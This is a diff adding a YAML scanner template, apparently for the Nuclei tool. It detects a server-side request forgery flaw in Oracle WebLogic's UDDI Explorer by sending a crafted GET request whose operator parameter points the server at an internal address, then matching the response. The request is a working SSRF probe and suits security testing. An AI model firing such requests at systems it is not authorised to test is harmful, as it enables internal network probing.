@@ -1,0 +1,18 @@
+id: weblogic-ssrf
+info:
+    name: weblogic-ssrf
+    author: xlens
+    severity: high
+    tags: xlens-seed,weblogic-ssrf
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/uddiexplorer/SearchPublicRegistries.jsp?rdoSearch=name&txtSearchname=sdf&txtSearchkey=&txtSearchfor=&selfor=Business+location&btnSubmit=Search&operator=http://127.1.1.1:700'
+      headers:
+        Cookie: publicinquiryurls=http://www-3.ibm.com/services/uddi/inquiryapi!IBM|http://www-3.ibm.com/services/uddi/v2beta/inquiryapi!IBM V2|http://uddi.rte.microsoft.com/inquire!Microsoft|http://services.xmethods.net/glue/inquire/uddi!XMethods|;
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - 'status_code == 200 && (contains(body, "&#39;127.1.1.1&#39;, port: &#39;700&#39;") || contains(body, "Socket Closed"))'
